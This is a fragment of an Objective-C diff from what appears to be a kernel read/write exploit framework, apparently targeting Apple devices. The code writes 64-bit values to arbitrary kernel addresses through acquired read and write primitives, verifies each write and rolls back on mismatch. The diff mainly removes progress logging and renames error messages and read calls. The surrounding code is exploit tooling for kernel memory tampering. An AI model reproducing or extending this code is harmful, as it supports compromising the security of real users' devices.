-            @"CLEAN_WRITE PROGRESS phase=verify current=%lu total=%lu pointer=%@ elapsed_ms=%llu",
-            (unsigned long)changedIndex, (unsigned long)changedCount,
-            Hex64(wordAddress), ElapsedMilliseconds(cleanWriteStart)]];
-        if (![self read64AtAddress:wordAddress value:&observed
+        if (![self aneRead64AtAddress:wordAddress value:&observed
                              error:&operationError] ||
             observed != desiredWords[index]) {
             if (!operationError) {
                 operationError = [NSError errorWithDomain:KRWErrorDomain
                     code:74 userInfo:@{NSLocalizedDescriptionKey:
-                        @"exact qword verification mismatch"}];
+                        @"exact 8-byte verification mismatch"}];
             }
             operationOK = NO;
             break;
         }
-        [self emit:[NSString stringWithFormat:
-            @"CLEAN_WRITE PROGRESS phase=verified current=%lu total=%lu pointer=%@ observed=%@ elapsed_ms=%llu",
-            (unsigned long)changedIndex, (unsigned long)changedCount,
-            Hex64(wordAddress), Hex64(observed),
-            ElapsedMilliseconds(cleanWriteStart)]];
     }
 
     if (!operationOK) {
         NSError *rollbackError = nil;
         BOOL rolledBack = YES;
         NSUInteger index = attempted.lastIndex;
-        NSUInteger rollbackIndex = 0;
         while (index != NSNotFound) {
             uint64_t wordAddress = shadowStart + index * sizeof(uint64_t);
-            ++rollbackIndex;
-            [self emit:[NSString stringWithFormat:
-                @"CLEAN_WRITE PROGRESS phase=rollback current=%lu total=%lu pointer=%@ elapsed_ms=%llu",
-                (unsigned long)rollbackIndex,
-                (unsigned long)attempted.count, Hex64(wordAddress),
-                ElapsedMilliseconds(cleanWriteStart)]];
             NSError *oneError = nil;
             BOOL issued = [self write64ExactAtAddress:wordAddress
                                                 value:originalWords[index]
                                                 error:&oneError];
             uint64_t observed = 0;
             BOOL verified = issued &&
-                [self read64AtAddress:wordAddress value:&observed
+                [self aneRead64AtAddress:wordAddress value:&observed
                                 error:&oneError] &&
                 observed == originalWords[index];
             if (!verified) {
@@ -5029,22 +4433,13 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             index = [attempted indexLessThanIndex:index];
         }
         return [self fail:[NSString stringWithFormat:
-            @"clean write failed (%@); rollback=%@%@",
+            @"ANE write failed (%@); rollback=%@%@",
             operationError.localizedDescription ?: @"unknown",
-            rolledBack ? @"PASS" : @"FAIL",
+            rolledBack ? @"succeeded" : @"failed",
             rollbackError ? [NSString stringWithFormat:@" (%@)",
                 rollbackError.localizedDescription] : @""]
                          code:75 error:error];
     }
-    NSString *writeRoute = UsesComposedExactWrite(_profile) ?
-        ComposedExactWriteRoute(_profile) : @"direct_exact";
-    [self emit:[NSString stringWithFormat:
-        @"CLEAN_WRITE PASS address=%@ size=0x%zx envelope=%@+0x%zx qwords=%lu changed=%lu neighbors_restored=1 route=%@ transient_target_zero=%d elapsed_ms=%llu",
-        Hex64(address), size, Hex64(shadowStart), shadowLength,
-        (unsigned long)wordCount, (unsigned long)changedCount,
-        writeRoute,
-        UsesComposedExactWrite(_profile),
-        ElapsedMilliseconds(cleanWriteStart)]];
     return YES;
 }
 
@@ -5082,7 +4477,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         ![self closeStableSocketCarrierWithError:error]) return NO;
     _readPrimitive = NULL;
     _writePrimitive = NULL;
-    [self emit:@"KRW DEINIT PASS relay_restored=1"];
     return YES;
 }
 
